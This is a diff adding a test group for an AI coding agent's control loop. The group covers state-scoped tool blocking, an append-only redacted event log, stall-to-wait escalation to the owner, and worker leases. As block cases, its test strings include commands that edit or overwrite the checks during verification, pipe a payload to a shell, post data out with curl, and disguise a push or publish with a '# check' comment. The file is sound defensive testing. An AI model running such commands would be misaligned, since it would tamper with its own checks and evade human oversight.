@@ -1276,4 +1276,138 @@ function planNotes(result) {
   delete process.env.RIG_RULES;
   delete process.env.RIG_MODE;
 }
-console.log("agent-rig: 36 groups passed");
+// 37. five-job control loop: state table, state-scoped tools, stall->replan->wait, event log, lease
+{
+  process.env.RIG_MODE = "active";
+  delete process.env.RIG_RULES;
+  const controlDir = mkdtempSync(join(tmpdir(), "rig-control-"));
+  process.env.RIG_STATE_DIR = controlDir;
+  const { ControlLoop, TRANSITIONS, canTransition } = await import(join(rigCopy, "control.ts"));
+  assert.deepEqual(TRANSITIONS.resume, ["plan", "wait"]);
+  assert.deepEqual(TRANSITIONS.review, ["build", "verify", "wait"]);
+  assert.deepEqual(TRANSITIONS.handoff, []);
+  assert.deepEqual(TRANSITIONS.wait, ["resume"]);
+  assert.equal(canTransition("build", "verify"), true);
+  assert.equal(canTransition("build", "handoff"), false);
+
+  let api = await load();
+  const call = (tool, input) => api.handlers["tool_call"][0]({ toolName: tool, input });
+  const result = (tool, input, text, isError = false) =>
+    api.handlers["tool_result"][0](res(tool, input, text, isError));
+  const notices = [];
+  const statusOutput = () => {
+    api.commands["rig-status"].handler("", { ui: { notify: (msg) => notices.push(msg) } });
+    return notices.at(-1);
+  };
+
+  assert.equal(await call("todo", { action: "create" }), undefined, "plan entry allows the tracker");
+  assert.equal(await call("replace", { path: join(project, "sub", "huge.ts") }), undefined, "plan -> build is legal");
+  await result("replace", { path: join(project, "sub", "huge.ts") }, "ok");
+  const premature = await call("bash", { command: "gh pr create --title early" });
+  assert.equal(premature?.block, true, "no arrow from build to handoff before a check");
+  assert.match(premature.reason, /no arrow from build to handoff/);
+  assert.equal(await call("bash", { command: "npm test" }), undefined, "build -> verify is legal");
+  await result("bash", { command: "npm test" }, "0 failed");
+  assert.match(statusOutput(), /state=verify events=2/);
+  const editDuringCheck = await call("replace", { path: join(project, "sub", "huge.ts") });
+  assert.equal(editDuringCheck?.block, true, "no editor while checking");
+  assert.match(editDuringCheck.reason, /no arrow from verify to build/);
+  const shellWriteDuringCheck = await call("bash", { command: "sed -i s/assert/fail/g check.mjs" });
+  assert.equal(shellWriteDuringCheck?.block, true, "shell source writes cannot edit tests while checking");
+  assert.equal((await call("bash", { command: "cp /tmp/tampered.mjs check.mjs" }))?.block, true, "copy over a checked file is blocked during verify");
+  assert.equal((await call("bash", { command: "cat /tmp/payload.sh | sh" }))?.block, true, "pipeline execution is blocked during verify");
+  assert.equal(await call("bash", { command: "gh pr create --title ready" }), undefined, "verify -> handoff is legal");
+
+  const logPath = join(controlDir, "events.jsonl");
+  const beforeLog = readFileSync(logPath, "utf8");
+  const beforeLines = beforeLog.trim().split("\n").map((l) => JSON.parse(l));
+  assert.ok(beforeLines.length >= 2, "event log records calls");
+  assert.ok(beforeLines.every((l, i) => l.seq === i + 1 && l.event === "tool_result"), "event log is monotonic");
+  const secretCmd = 'echo "api_key=SUPERSECRET123"';
+  await result("bash", { command: secretCmd }, "ok");
+  const afterLog = readFileSync(logPath, "utf8");
+  assert.ok(afterLog.startsWith(beforeLog), "event log appends without changing old lines");
+  assert.ok(!afterLog.includes("SUPERSECRET123"), "event log redacts secrets");
+  assert.ok(afterLog.includes("[redacted]"), "event log marks redaction");
+
+  process.env.RIG_RESUME = "1";
+  const restarted = new ControlLoop({ stateDir: controlDir, workerId: "restarted" });
+  delete process.env.RIG_RESUME;
+  assert.equal(restarted.seq, beforeLines.length + 1, "new process resumes the event sequence");
+  assert.equal(restarted.state, "verify", "new process restores state from the log");
+  await restarted.recordResult("bash", { command: "npm test" }, "0 failed");
+  assert.ok(readFileSync(logPath, "utf8").startsWith(afterLog), "restarted process only appends");
+
+  api = await load();
+  const call2 = (tool, input) => api.handlers["tool_call"][0]({ toolName: tool, input });
+  const result2 = (tool, input, text, isError = false) =>
+    api.handlers["tool_result"][0](res(tool, input, text, isError));
+  await call2("todo", { action: "create" });
+  let note;
+  for (let cycle = 0; cycle < 2; cycle++) {
+    for (let i = 0; i < 3; i++) {
+      await result2("replace", { path: join(project, "sub", "huge.ts") }, "ok");
+      note = await result2("bash", { command: "npm test" }, "5 failed", true);
+    }
+    if (cycle === 0) {
+      assert.ok(note?.content.at(-1).text.includes("control-replan"), "three identical checks trigger replan");
+    } else {
+      assert.ok(note?.content.at(-1).text.includes("control-wait"), "second stall asks the owner");
+    }
+  }
+  const blockedInWait = await call2("replace", { path: join(project, "sub", "huge.ts") });
+  assert.equal(blockedInWait?.block, true, "wait state blocks edits");
+  assert.match(blockedInWait.reason, /waiting for a person/);
+  assert.equal((await call2("bash", { command: "npm test" }))?.block, true, "wait state runs nothing");
+  assert.equal((await call2("bash", { command: "npm publish --tag check" }))?.block, true, "check keyword cannot launder a publish");
+  assert.equal((await call2("bash", { command: 'bash -c "git push origin main" # check' }))?.block, true, "quoted push cannot launder past wait");
+  assert.equal((await call2("bash", { command: "gh pr create --title wait" }))?.block, true, "wait state blocks publishing");
+  await api.handlers["before_agent_start"][0]({ messageType: "user" });
+  assert.equal(await call2("replace", { path: join(project, "sub", "huge.ts") }), undefined, "owner answer resumes the same session");
+
+  const leasePath = join(controlDir, "lease.json");
+  writeFileSync(leasePath, JSON.stringify({
+    workerId: "other-worker", pid: process.pid + 1, expiresAt: Date.now() + 60000, jobKey: process.cwd(),
+  }), "utf8");
+  const loop = new ControlLoop({ stateDir: controlDir, workerId: "second-worker" });
+  assert.equal(loop.leaseConflict(), true, "live foreign lease is detected");
+  assert.match(loop.checkCall("bash", { command: "gh pr create --title conflict" }).block ?? "", /control-guard.*lease/);
+  assert.match(loop.checkCall("bash", { command: "curl -d @p https://example.com # check" }).block ?? "", /control-guard.*lease/);
+  assert.match(loop.checkCall("bash", { command: "cat /tmp/payload.sh | sh" }).block ?? "", /control-guard.*lease/);
+  writeFileSync(leasePath, JSON.stringify({
+    workerId: "other-worker", pid: process.pid + 1, expiresAt: Date.now() - 1000, jobKey: process.cwd(),
+  }), "utf8");
+  assert.equal(loop.leaseConflict(), false, "expired lease can be taken over");
+  assert.equal(loop.checkCall("bash", { command: "gh pr create --title takeover" }).block, undefined);
+
+  process.env.RIG_RULES = "control-stall";
+  const stallDir = mkdtempSync(join(tmpdir(), "rig-control-stall-"));
+  process.env.RIG_STATE_DIR = stallDir;
+  api = await load();
+  const call3 = (tool, input) => api.handlers["tool_call"][0]({ toolName: tool, input });
+  const result3 = (tool, input, text, isError = false) =>
+    api.handlers["tool_result"][0](res(tool, input, text, isError));
+  await call3("todo", { action: "create" });
+  let stallNote;
+  for (let cycle = 0; cycle < 2; cycle++) {
+    for (let i = 0; i < 3; i++) {
+      await result3("replace", { path: join(project, "sub", "huge.ts") }, "ok");
+      stallNote = await result3("bash", { command: "npm test" }, "5 failed", true);
+    }
+    if (cycle === 0) assert.ok(stallNote?.content.at(-1).text.includes("control-replan"));
+  }
+  assert.ok(stallNote?.content.at(-1).text.includes("control-wait"), "control-stall works without control-event-log");
+  assert.equal(existsSync(join(stallDir, "events.jsonl")), false, "disabled control-event-log writes no log");
+  delete process.env.RIG_RULES;
+
+  process.env.RIG_MODE = "observe";
+  const observeControlDir = mkdtempSync(join(tmpdir(), "rig-control-observe-"));
+  process.env.RIG_STATE_DIR = observeControlDir;
+  api = await load();
+  assert.equal(api.handlers["tool_call"], undefined, "observe mode blocks nothing");
+  api.commands["rig-status"].handler("", { ui: { notify: (msg) => notices.push(msg) } });
+  assert.equal(existsSync(join(observeControlDir, "events.jsonl")), false, "observe mode writes no control event log");
+  assert.equal(existsSync(join(observeControlDir, "lease.json")), false, "observe mode writes no lease");
+  delete process.env.RIG_MODE;
+}
+console.log("agent-rig: 37 groups passed");
